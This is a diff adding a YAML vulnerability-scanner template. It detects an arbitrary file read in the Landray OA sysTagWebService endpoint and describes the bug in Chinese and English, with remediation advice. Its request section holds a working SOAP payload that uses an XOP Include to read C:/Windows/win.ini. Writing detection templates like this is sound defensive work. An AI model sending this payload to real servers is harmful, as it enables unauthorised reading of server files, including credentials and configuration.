@@ -1,0 +1,88 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2224
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /sys/webservice/sysTagWebService
+    Headers: |-
+      Content-Type: multipart/related; boundary=----4upt9dwdca8rtwq9osuz
+      SOAPAction: ""
+      Content-Disposition: form-data; name="a"
+    PostData: |-
+      <soapenv:Envelope xmlns:soapenv="http://schemas.xmlsoap.org/soap/envelope/" xmlns:web="http://webservice.tag.sys.kmss.landray.com/">
+      <soapenv:Header/>
+      <soapenv:Body>
+      <web:getGroups>
+      <arg0>
+      <beginTimeStamp>a</beginTimeStamp>
+      <count><xop:Include xmlns:xop="http://www.w3.org/2004/08/xop/include" href="file:///C:/Windows/win.ini"/></count>
+      </arg0>
+      </web:getGroups>
+      </soapenv:Body>
+      </soapenv:Envelope>
+      ------4upt9dwdca8rtwq9osuz--
+    AdditionalParams: ""
+    Remark: 探测请求：路径穿越/文件读取读取特征文件（只读）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      [fonts]
+      for 16-bit app support
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - landray
+Tags:
+  - path-traversal
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 蓝凌OA WebService sysTagWebService 任意文件读取漏洞
+    Description: |-
+      Superhero nday POC 2025-01-06 09:16
+      路径穿越/文件读取读取特征文件（win.ini），响应命中文件内容特征即判定；只读探测。
+      open_basedir/反代规范化/接口需鉴权时漏报；软 404 由内容特征兜底。
+    Solution: 对文件路径参数做白名单校验并规范化（拒绝 `..`）；限制可读目录；最小权限运行。
+    AffectedProducts: 蓝凌OA WebService sysTagWebService 任意文件读取漏洞
+  en:
+    Name: Landray Arbitrary File Read
+    Description: |-
+      Path traversal reading a signature file (win.ini); file-content signatures confirm it. Read-only.
+      Misses with open_basedir, proxy normalization, or authenticated endpoints.
+    Solution: Whitelist-validate and normalize file path parameters (reject `..`); restrict readable directories; run with least privilege.
+    AffectedProducts: Landray
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
